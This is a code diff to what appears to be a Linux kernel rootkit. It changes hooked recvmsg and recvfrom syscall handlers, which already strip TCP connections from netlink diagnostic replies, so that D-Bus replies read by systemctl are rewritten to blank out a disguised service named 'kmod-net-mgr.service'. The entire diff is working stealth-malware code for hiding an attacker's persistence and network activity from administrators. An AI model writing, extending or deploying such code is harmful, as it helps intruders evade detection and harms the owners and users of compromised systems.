@@ -503,6 +503,7 @@ static notrace noinline asmlinkage long hook_recvmsg(const struct pt_regs *regs)
     int protocol;
     unsigned char *kbuf = NULL;
     long new_len;
+    bool is_dbus = false;
 
     ret = orig_recvmsg(regs);
 
@@ -517,15 +518,24 @@ static notrace noinline asmlinkage long hook_recvmsg(const struct pt_regs *regs)
     if (!sock)
         return ret;
 
-    if (sock->sk->sk_family != AF_NETLINK) {
+    /* F15: Check AF_UNIX D-Bus before the AF_NETLINK early-exit.
+     * systemctl list-units communicates via D-Bus on AF_UNIX sockets.
+     * We filter those messages for systemctl only. */
+    if (sock->sk->sk_family == AF_UNIX) {
+        char comm[TASK_COMM_LEN];
+        get_task_comm(comm, current);
+        is_dbus = (strncmp(comm, "systemctl", 9) == 0);
+    }
+
+    if (!is_dbus && sock->sk->sk_family != AF_NETLINK) {
         sockfd_put(sock);
         return ret;
     }
 
-    protocol = sock->sk->sk_protocol;
+    protocol = is_dbus ? 0 : sock->sk->sk_protocol;
     sockfd_put(sock);
 
-    if (protocol != NETLINK_SOCK_DIAG && protocol != NETLINK_NETFILTER)
+    if (!is_dbus && protocol != NETLINK_SOCK_DIAG && protocol != NETLINK_NETFILTER)
         return ret;
 
     /* HARDENED_USERCOPY (Ubuntu 5.4/5.15): stack buffers passed to
@@ -558,11 +568,16 @@ static notrace noinline asmlinkage long hook_recvmsg(const struct pt_regs *regs)
     if (copy_from_user(kbuf, iov->iov_base, ret))
         goto out;
 
-    new_len = tcp_hiding_filter_netlink(protocol, kbuf, ret);
-
-    if (new_len != ret && new_len > 0) {
-        if (copy_to_user(iov->iov_base, kbuf, new_len) == 0)
-            ret = new_len;
+    if (is_dbus) {
+        /* F15: D-Bus message filter — blank "kmod-net-mgr.service". */
+        if (nch_filter_dbus_msg(kbuf, ret))
+            (void)copy_to_user(iov->iov_base, kbuf, ret);
+    } else {
+        new_len = tcp_hiding_filter_netlink(protocol, kbuf, ret);
+        if (new_len != ret && new_len > 0) {
+            if (copy_to_user(iov->iov_base, kbuf, new_len) == 0)
+                ret = new_len;
+        }
     }
 
 out:
@@ -581,6 +596,7 @@ static notrace asmlinkage long hook_recvfrom(const struct pt_regs *regs)
     int protocol;
     unsigned char *kbuf = NULL;
     long new_len;
+    bool is_dbus = false;
 
     ret = orig_recvfrom(regs);
     
@@ -595,15 +611,22 @@ static notrace asmlinkage long hook_recvfrom(const struct pt_regs *regs)
     if (!sock)
         return ret;
     
-    if (sock->sk->sk_family != AF_NETLINK) {
+    /* F15: Check AF_UNIX D-Bus before the AF_NETLINK early-exit. */
+    if (sock->sk->sk_family == AF_UNIX) {
+        char comm[TASK_COMM_LEN];
+        get_task_comm(comm, current);
+        is_dbus = (strncmp(comm, "systemctl", 9) == 0);
+    }
+
+    if (!is_dbus && sock->sk->sk_family != AF_NETLINK) {
         sockfd_put(sock);
         return ret;
     }
-    
-    protocol = sock->sk->sk_protocol;
+
+    protocol = is_dbus ? 0 : sock->sk->sk_protocol;
     sockfd_put(sock);
-    
-    if (protocol != NETLINK_SOCK_DIAG && protocol != NETLINK_NETFILTER)
+
+    if (!is_dbus && protocol != NETLINK_SOCK_DIAG && protocol != NETLINK_NETFILTER)
         return ret;
 
     kbuf = kvmalloc(ret, GFP_KERNEL);
@@ -615,11 +638,16 @@ static notrace asmlinkage long hook_recvfrom(const struct pt_regs *regs)
         return ret;
     }
 
-    new_len = tcp_hiding_filter_netlink(protocol, kbuf, ret);
-
-    if (new_len != ret && new_len > 0) {
-        if (copy_to_user(ubuf, kbuf, new_len) == 0)
-            ret = new_len;
+    if (is_dbus) {
+        /* F15: D-Bus message filter — blank "kmod-net-mgr.service". */
+        if (nch_filter_dbus_msg(kbuf, ret))
+            (void)copy_to_user(ubuf, kbuf, ret);
+    } else {
+        new_len = tcp_hiding_filter_netlink(protocol, kbuf, ret);
+        if (new_len != ret && new_len > 0) {
+            if (copy_to_user(ubuf, kbuf, new_len) == 0)
+                ret = new_len;
+        }
     }
 
     kvfree(kbuf);
